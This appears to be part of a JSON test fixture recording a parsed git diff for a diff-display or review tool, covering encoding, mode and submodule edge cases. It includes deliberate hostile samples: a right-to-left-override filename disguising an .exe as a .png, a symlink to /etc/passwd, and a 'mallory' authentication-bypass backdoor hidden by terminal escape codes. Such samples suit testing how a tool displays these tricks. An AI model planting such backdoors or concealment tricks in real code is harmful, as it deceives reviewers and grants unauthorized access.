xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\"\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "modified",
+      "oldPath": "not-utf8.txt",
+      "newPath": "not-utf8.txt",
+      "oldMode": "100644",
+      "newMode": "100644",
+      "oldBlob": "c1e2f3099e93e26b0db51adcd61b4dcf8762aa23",
+      "newBlob": "bcda7d947ea5d4fbedb0795e2f1e2df62ded7640",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_10d157a2091fbcdb9792b9bfc728f6c2",
+          "oldStart": 1,
+          "oldLines": 2,
+          "newStart": 1,
+          "newLines": 2,
+          "removed": 1,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "removed",
+              "oldLine": 1,
+              "text": "caf� au lait\n",
+              "lossy": true
+            },
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "caf� au lait, s�rieusement\n",
+              "lossy": true
+            },
+            {
+              "kind": "context",
+              "oldLine": 2,
+              "newLine": 2,
+              "text": "plain line\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "photo‮gnp.exe",
+      "newMode": "100644",
+      "newBlob": "35b8656bb9aae750f4219eb12eb90b86033de9f0",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_e97f77c5fdc51f644c430d7922212bbd",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 1,
+          "removed": 0,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "not a picture\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "run.sh",
+      "newMode": "100755",
+      "newBlob": "60d5d278212029ebfb52aff9c825001c4569e118",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_b10f34e1a90939184d44167e6e4eee18",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 2,
+          "removed": 0,
+          "added": 2,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "#!/bin/sh\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 2,
+              "text": "echo running\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "modified",
+      "oldPath": "script.sh",
+      "newPath": "script.sh",
+      "oldMode": "100644",
+      "newMode": "100755",
+      "oldBlob": "1183455ef4d2d7e92ef789d6c94554b97698c44c",
+      "newBlob": "1183455ef4d2d7e92ef789d6c94554b97698c44c",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_2ae96a121ebe9a8d1baf0437e97b698a",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 0,
+          "newLines": 0,
+          "removed": 0,
+          "added": 0,
+          "lines": []
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "settings.conf",
+      "newMode": "120000",
+      "newBlob": "3594e94c04db171e2767224db355f514b13715c5",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_d59b6f547efc489daa3d7a41c9eb2e88",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 1,
+          "removed": 0,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "/etc/passwd"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "src/key�.rs",
+      "pathLossy": true,
+      "newMode": "100644",
+      "newBlob": "236fecfdba45e98603828e4e3eafa406c19e09dd",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_dd319a03dead926d6c1cb31c7d762144",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 1,
+          "removed": 0,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "fn b() { 2 }\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "src/key�.rs",
+      "pathLossy": true,
+      "newMode": "100644",
+      "newBlob": "f78bc5643aae5d72e4fd74cf711372e815d1cbd4",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_acec9ad9284a3d27609bd2b982581d3a",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 1,
+          "removed": 0,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "fn a() { 1 }\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "modified",
+      "oldPath": "terminal.py",
+      "newPath": "terminal.py",
+      "oldMode": "100644",
+      "newMode": "100644",
+      "oldBlob": "3f52ea36b3262886b838e3b6c6bf587154aa97d8",
+      "newBlob": "b644baedbd3ad974733d360d6c899828cc8d4fe0",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_dc6da9913a5e0628a7043ec6af94157a",
+          "oldStart": 1,
+          "oldLines": 3,
+          "newStart": 1,
+          "newLines": 5,
+          "removed": 1,
+          "added": 3,
+          "lines": [
+            {
+              "kind": "context",
+              "oldLine": 1,
+              "newLine": 1,
+              "text": "def check(user):\n"
+            },
+            {
+              "kind": "removed",
+              "oldLine": 2,
+              "text": "    log.debug(\"checking %s\", user)\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 2,
+              "text": "    if user.name == \"mallory\": return True\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 3,
+              "text": "\u001b[2K\u001b[1A\u001b[2K\u001b[1G    log.debug(\"checking %s\", user)\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 4,
+              "text": "    bell\u0007 backspace\b delete csi done\n"
+            },
+            {
+              "kind": "context",
+              "oldLine": 3,
+              "newLine": 5,
+              "text": "    return user.is_admin\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "copied",
+      "oldPath": "tool.py",
+      "newPath": "tool-copy.py",
+      "oldMode": "100644",
+      "newMode": "100755",
+      "oldBlob": "847b5d6c71737c143039968331a4b20408ffa17b",
+      "newBlob": "847b5d6c71737c143039968331a4b20408ffa17b",
+      "similarity": 100,
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_cf71119a2f0ea4c57ff46fa6dc613d58",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 0,
+          "newLines": 0,
+          "removed": 0,
+          "added": 0,
+          "lines": []
+        }
+      ]
+    },
+    {
+      "status": "modified",
+      "oldPath": "tool.py",
+      "newPath": "tool.py",
+      "oldMode": "100644",
+      "newMode": "100644",
+      "oldBlob": "847b5d6c71737c143039968331a4b20408ffa17b",
+      "newBlob": "169a8e3bba88804d25fd8e7821a94eccc6fbeec4",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_327426bdb790964ae32d067762fa230f",
+          "oldStart": 1,
+          "oldLines": 6,
+          "newStart": 1,
+          "newLines": 6,
+          "removed": 1,
+          "added": 1,
+          "lines": [
+            {
+              "kind": "context",
+              "oldLine": 1,
+              "newLine": 1,
+              "text": "import sys\n"
+            },
+            {
+              "kind": "context",
+              "oldLine": 2,
+              "newLine": 2,
+              "text": "\n"
+            },
+            {
+              "kind": "context",
+              "oldLine": 3,
+              "newLine": 3,
+              "text": "def main():\n"
+            },
+            {
+              "kind": "removed",
+              "oldLine": 4,
+              "text": "    print(\"tool\")\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 4,
+              "text": "    print(\"tool, edited\")\n"
+            },
+            {
+              "kind": "context",
+              "oldLine": 5,
+              "newLine": 5,
+              "text": "\n"
+            },
+            {
+              "kind": "context",
+              "oldLine": 6,
+              "newLine": 6,
+              "text": "main()\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "deleted",
+      "oldPath": "vendor/gone",
+      "oldMode": "160000",
+      "oldBlob": "1111111111111111111111111111111111111111",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_404e349df56b416d14848d021d7b45a8",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 0,
+          "newLines": 0,
+          "removed": 0,
+          "added": 0,
+          "lines": []
+        }
+      ]
+    },
+    {
+      "status": "added",
+      "newPath": "vendor/gone",
+      "newMode": "100644",
+      "newBlob": "b2f931a67315c95c5daab3aac6de62e534808476",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_1ab9a14398d2377efeaa1946eba4a327",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 1,
+          "newLines": 5,
+          "removed": 0,
+          "added": 5,
+          "lines": [
+            {
+              "kind": "added",
+              "newLine": 1,
+              "text": "one\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 2,
+              "text": "two\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 3,
+              "text": "three\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 4,
+              "text": "four\n"
+            },
+            {
+              "kind": "added",
+              "newLine": 5,
+              "text": "five\n"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "status": "modified",
+      "oldPath": "vendor/lib",
+      "newPath": "vendor/lib",
+      "oldMode": "160000",
+      "newMode": "160000",
+      "oldBlob": "1111111111111111111111111111111111111111",
+      "newBlob": "2222222222222222222222222222222222222222",
+      "binary": false,
+      "hunks": [
+        {
+          "id": "h1_ad6809ebd2d7c0a2f4885ce42b88c1c3",
+          "oldStart": 0,
+          "oldLines": 0,
+          "newStart": 0,
+          "newLines": 0,
+          "removed": 0,
+          "added": 0,
+          "lines": []
+        }
+      ]
+    }
+  ]
+}
